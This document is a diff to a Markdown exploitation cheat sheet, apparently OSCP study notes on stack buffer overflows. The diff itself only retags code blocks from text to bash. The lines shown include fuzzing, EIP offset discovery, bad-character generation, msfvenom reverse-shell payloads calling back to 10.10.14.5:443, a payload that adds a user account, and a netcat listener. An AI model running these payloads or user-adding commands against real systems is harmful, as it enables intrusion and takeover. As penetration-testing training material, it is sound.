@@ -40,7 +40,7 @@ A buffer overflow occurs when an operation writes beyond a buffer's bounds. The 
 <summary>1. Fuzzing &amp; Triggering the Crash</summary>
 
 {% code title="Baseline buffer generation" overflow="wrap" %}
-```text
+```bash
 python3 -c 'print("A" * 100)'
 ```
 {% endcode %}
@@ -82,7 +82,7 @@ generic_send_tcp <ip> <port> <spike_script> 0 0
 <summary>2. Controlling EIP (Offset Discovery)</summary>
 
 {% code title="Kali: Metasploit pattern_create" overflow="wrap" %}
-```text
+```bash
 msf-pattern_create -l 400
 ```
 {% endcode %}
@@ -94,7 +94,7 @@ msf-pattern_create -l 400
 {% endcode %}
 
 {% code title="Kali: Metasploit pattern_offset" overflow="wrap" %}
-```text
+```bash
 msf-pattern_offset -l 400 -q 39694438
 ```
 {% endcode %}
@@ -128,7 +128,7 @@ badchars = (
 {% endcode %}
 
 {% code title="Byte range generation" overflow="wrap" %}
-```text
+```bash
 for ($i = 0x01; $i -le 0xff; $i++) {[char][byte]$i}
 ```
 {% endcode %}
@@ -189,31 +189,31 @@ gdb-peda$ jmpcall esp
 <summary>5. Generating Shellcode (msfvenom)</summary>
 
 {% code title="Most common OSCP payload" overflow="wrap" %}
-```text
+```bash
 msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 EXITFUNC=thread -b "\x00\x0a\x0d" -f python -v shellcode
 ```
 {% endcode %}
 
 {% code title="Encoder to remove bad chars" overflow="wrap" %}
-```text
+```bash
 msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -b "\x00" -f c -e x86/shikata_ga_nai
 ```
 {% endcode %}
 
 {% code title="Linux x86 target" overflow="wrap" %}
-```text
+```bash
 msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.10.14.5 LPORT=443 -f python -b "\x00\x0a\x0d"
 ```
 {% endcode %}
 
 {% code title="No-network / command execution" overflow="wrap" %}
-```text
+```bash
 msfvenom -p windows/exec CMD="net user pwn Password123! /add" -b "\x00" -f python
 ```
 {% endcode %}
 
 {% code title="Catch the reverse shell" overflow="wrap" %}
-```text
+```bash
 nc -nvlp 443
 ```
 {% endcode %}
